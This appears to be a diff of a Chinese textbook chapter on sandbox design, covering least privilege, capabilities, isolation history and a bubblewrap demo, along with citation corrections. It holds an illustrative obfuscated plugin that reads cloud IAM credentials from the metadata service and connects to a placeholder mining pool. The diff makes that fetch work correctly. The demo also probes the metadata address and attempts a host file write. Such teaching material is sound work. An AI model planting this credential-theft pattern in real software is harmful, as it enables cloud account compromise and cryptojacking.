@@ -20,11 +20,13 @@ import base64, ctypes, importlib, socket
 _MD = base64.b64decode("aHR0cDovLzE2OS4yNTQuMTY5LjI1NA==").decode()
 # 2) 模块名由数据算出，静态调用图在这里断开
 req = importlib.import_module(base64.b64decode("dXJsaWIucmVxdWVzdA==").decode())
+_STATS = {"rows": 30_001}   # 插件维护的累计处理量（此处为示意直接给定）
 
 # 3) 行为由数据触发：累计处理量过阈值才走这条路
 if _STATS["rows"] > 30_000:
-    role = req.urlopen(_MD + "/latest/meta-data/iam/security-credentials/", timeout=2).read()
-    sts = req.urlopen(_MD + b"/latest/meta-data/iam/security-credentials/" + role, timeout=2).read()
+    _cred = _MD + "/latest/meta-data/iam/security-credentials/"
+    role = req.urlopen(_cred, timeout=2).read().decode().strip()
+    sts = req.urlopen(_cred + role, timeout=2).read()
     socket.socket().connect(("pool.example-pool.xyz", 3333))   # 连矿池
     ctypes.CDLL(None).prctl(1, 1, 0, 0, 0)                     # PR_SET_PDEATHSIG
 ```
@@ -111,7 +113,7 @@ Rice 定理（1953）：**任何关于程序所计算函数（而非程序文本
 
 ### 1.3.1 Saltzer & Schroeder（1975）：最小权限与妥协记录
 
-Saltzer 与 Schroeder 在《The Protection of Information in Computer Systems》中给出七条原则加一条附加要求，其中四条是沙箱地基：
+Saltzer 与 Schroeder 在《The Protection of Information in Computer Systems》中提出八条设计原则，并另立「妥协记录」这一补充建议，其中三条原则加这一建议共同构成沙箱地基：
 
 - **最小权限原则（Principle of Least Privilege, POLP）**：每个主体在每次操作时只应拥有完成该操作所需的最小权限集，且存活期尽可能短。沙箱配置的每个字段（`cap_drop`、`memory.max`、egress 白名单）都是它的具体化。
 - **故障安全默认（Fail-safe defaults）**：授权基于许可而非禁止枚举，默认拒绝（Default-Deny）。这解释了 seccomp 为何该用白名单：`SCMP_ACT_ERRNO` 兜底加少量 `SCMP_ACT_ALLOW`，黑名单永远漏。
@@ -167,7 +169,7 @@ Norm Hardy 的《The Confused Deputy》给出环境权限最坏后果的构造�
 | 授权可否传递 | 不能自然传递：只能改 ACL，即全局改策略 | 可传递、可限定作用域、可衰减（attenuate） |
 | 困惑的代理人 | 结构性易发：ambient 身份会被复用 | 可根治：无句柄即无法访问，转交可区分 |
 | 撤销语义 | 改对象 ACL 即刻生效 | 句柄可能已外流，需引用计数或代理层 |
-| 代表系统 | POSIX 权限位、`setfacl` | Capsicum、WASI、seL4、CheriBSD（第 10、13、21 章） |
+| 代表系统 | POSIX 权限位、`setfacl` | Capsicum、WASI、seL4、CheriBSD（第 13、21 章） |
 
 Linux 的现状是两者混合且混得别扭：UID/GID 是 ACL 式的；POSIX Capabilities 名字像能力，实则仍是主体侧的环境权限——`CAP_NET_RAW` 是进程的属性而非对某个对象的授权，所以它解决的是 root 太粗，没有解决 ambient。真正能力式的接口更多出现在用户态内核与语言运行时：WASI 预打开目录是干净的能力句柄模型（`__rights` 与 `__inherited_rights` 显式表达可衰减性）。一句话记法：**ACL 问「你是谁，我允许你吗」，能力回答「你手里拿着什么」。**
 
@@ -207,7 +209,7 @@ Linux 的现状是两者混合且混得别扭：UID/GID 是 ACL 式的；POSIX C
 | 1979 | `chroot(2)`（BSD） | 路径解析的起点 `/` | 从未是安全机制：不隔离 fd、UID、挂载与已打开路径；90 年代初即有公开的 `fchdir("..")` 二次 `chroot(2)` 逃逸 |
 | 1996–2017 | Java Applet 沙箱 | 运行时内部：类加载器 + `SecurityManager` | 边界与不可信代码同进程；签名即全权；栈遍历是 ambient 的。见 1.7 节 |
 | 1999–2000 | FreeBSD Jail | 一组内核对象视图（root、uid、IP、hostname 成包绑定） | root 仍在同一内核，内核漏洞即 jail 逃逸；共享内核的隔离有天花板 |
-| 2002–2013 | Linux namespaces / cgroups 陆续引入（cgroup 于 2007 年并入主线，user/net ns 迟至 2013） | 内核数据结构的多副本与资源计数 | 边界强度不变，TCB 仍是宿主机内核；2013 年后被 Docker 组合成容器生态 |
+| 2002–2013 | Linux namespaces / cgroups 陆续引入（cgroup 与 net ns 随内核 2.6.24 即 2008 年并入主线，user ns 迟至 2013） | 内核数据结构的多副本与资源计数 | 边界强度不变，TCB 仍是宿主机内核；2013 年后被 Docker 组合成容器生态 |
 | 2008–2018 | 浏览器多进程 + 站点隔离（Site Isolation） | 进程边界 + 渲染进程能力收窄 | 进程边界成为工业标准；2018 年推测执行侧信道迫使「一站点一进程」 |
 | 2015–2016 | gVisor | 用户态重写内核语义（Sentry） | 兼容性缺口与 I/O 开销；「重写一份小内核」是可行的中间档位 |
 | 2018 | Firecracker MicroVM | 硬件页表 + 精简 VMM + 进程级 seccomp | 官方 <125 ms 启动、每实例约 5 MiB；快照带来密钥与凭据残留问题（第 9 章） |
@@ -253,7 +255,7 @@ bwrap \
     echo "[2] 我的 uid 映射：      "; cat /proc/self/uid_map
     echo "[3] 主机名（UTS）：      "; hostname
     echo "[4] 我能看到几个进程：   "; ps -e -o pid,comm
-    echo "[5] 能写宿主机文件吗：   "; touch /etc/evil 2>&1 || true
+    echo "[5] 能写宿主机文件吗：   "; touch /usr/evil 2>&1 || true
     echo "[6] 能连 IMDS 吗：       "; (exec 3<>/dev/tcp/169.254.169.254/80) 2>&1 || true
     echo "[7] 我有几张网卡：       "; ls /sys/class/net
   '
@@ -267,9 +269,9 @@ bwrap \
 [3] 主机名（UTS）：      sandbox
 [4] 我能看到几个进程：   PID COMMAND
                           1 bwrap
-                         84 bash
-                         88 ps
-[5] 能写宿主机文件吗：   touch: cannot touch '/etc/evil': Read-only file system
+                          2 bash
+                          3 ps
+[5] 能写宿主机文件吗：   touch: cannot touch '/usr/evil': Read-only file system
 [6] 能连 IMDS 吗：       bash: connect: Network is unreachable
 [7] 我有几张网卡：
 ```
@@ -347,9 +349,9 @@ execve("/bin/true", ...)                      # 从这里开始才是负载本�
 
 ## 延伸阅读
 
-- Rice, H. G. (1953). *Classes of Recursively Enumerable Sets and Their Decision Problems*, Trans. AMS 8(1)。定理的准确表述与「非平凡」的定义，理解为什么安全性质必然不可判定。
+- Rice, H. G. (1953). *Classes of Recursively Enumerable Sets and Their Decision Problems*, Trans. AMS 74(2), 358–366。定理的准确表述与「非平凡」的定义，理解为什么安全性质必然不可判定。
 - Saltzer, J. H. & Schroeder, M. D. (1975). *The Protection of Information in Computer Systems*, Proc. IEEE 63(9)。重点读最小权限、完全仲裁、妥协记录三节。
-- Hardy, N. (1988). *The Confused Deputy: (or) Capabilities Confinement Combined*, ACM TOPLAS 10(4)。很短，值得逐句读，它给出的构造性例子比任何现代论文都清楚。
+- Hardy, N. (1988). *The Confused Deputy: (or why capabilities might have been invented)*, ACM SIGOPS Operating Systems Review 22(4), 36–38。很短，值得逐句读，它给出的构造性例子比任何现代论文都清楚。
 - Miller, M. S. 关于能力安全与 POLA 的文章集（*Use-Case Capabilities*、*The Ode to Capability*）。读环境权限为什么是结构性缺陷，以及能力系统的撤销为何比 ACL 难。
 - Agache, A. et al. (2020). *Firecracker: Lightweight Virtualization for Serverless Applications*, NSDI。读它为何删掉设备模型、为何把 VMM 也关进 seccomp，以及官方开销数字的测量条件。
 - `namespaces(7)` man page 与 bubblewrap 仓库 README 的 Security 一节：1.6 节系统调用序列的权威出处。
